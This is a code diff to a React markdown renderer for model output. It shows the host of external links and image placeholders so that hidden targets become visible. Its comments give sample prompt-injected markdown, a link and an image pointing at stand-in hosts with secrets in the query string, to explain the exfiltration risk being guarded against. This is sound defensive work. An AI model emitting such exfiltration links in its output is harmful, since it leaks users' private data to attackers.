@@ -1,6 +1,7 @@
 import React from 'react';
 import ReactMarkdown, { type Components } from 'react-markdown';
 import remarkGfm from 'remark-gfm';
+import { hostOf } from './links.ts';
 import { DataTable, type Column } from '../data/DataTable.tsx';
 
 /*
@@ -67,16 +68,24 @@ const components: Components = {
     <blockquote className="m-0 pl-3 border-l-2 border-border text-text-muted">{children}</blockquote>
   ),
   hr: () => <hr className="w-full border-0 border-t border-rule m-0" />,
-  a: ({ href, children }) => (
-    <a
-      href={href}
-      target="_blank"
-      rel="noopener noreferrer"
-      className="text-accent-text underline underline-offset-2"
-    >
-      {children}
-    </a>
-  ),
+  // Link text can hide the target (`[docs](https://evil/?d=<note text>)`), so external links
+  // always show their host after the text: an injected exfil URL is visible before the click.
+  a: ({ href, children }) => {
+    const host = hostOf(href);
+    return (
+      <>
+        <a
+          href={href}
+          target="_blank"
+          rel="noopener noreferrer"
+          className="text-accent-text underline underline-offset-2"
+        >
+          {children}
+        </a>
+        {host && <span className="ml-1 text-[11px] text-text-muted">↗ {host}</span>}
+      </>
+    );
+  },
   // Never auto-load images from model output: a prompt-injected `![](https://x/?d=<secret>)`
   // would exfiltrate data via the request with zero clicks. Show an explicit link instead.
   img: ({ src, alt }) =>
@@ -87,7 +96,7 @@ const components: Components = {
         rel="noopener noreferrer"
         className="text-accent-text underline underline-offset-2"
       >
-        {alt?.trim() || 'Image'} (external image)
+        {alt?.trim() || 'Image'} (external image{hostOf(src) ? `, ${hostOf(src)}` : ''})
       </a>
     ) : null,
   // Fenced blocks arrive as <pre><code>; inline code has no <pre> parent.
